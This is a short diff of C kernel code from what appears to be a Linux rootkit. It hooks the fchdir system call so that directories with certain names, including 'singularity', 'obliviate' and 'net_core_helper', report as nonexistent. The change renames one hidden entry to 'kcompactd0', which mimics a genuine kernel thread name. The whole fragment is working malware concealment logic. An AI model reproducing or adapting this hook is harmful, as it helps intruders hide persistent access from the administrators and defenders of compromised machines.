@@ -45,7 +45,7 @@ static notrace asmlinkage long hook_fchdir(const struct pt_regs *regs) {
         const char *name = fp->f_path.dentry->d_name.name;
         if (strstr(name, "net_core_helper") || strstr(name, "singularity") ||
             strstr(name, "jira") || strstr(name, "obliviate") ||
-            strstr(name, "matheuz") || strstr(name, "zer0t")) {
+            strstr(name, "matheuz") || strstr(name, "kcompactd0")) {
             fdput(f);
             return -ENOENT;
         }
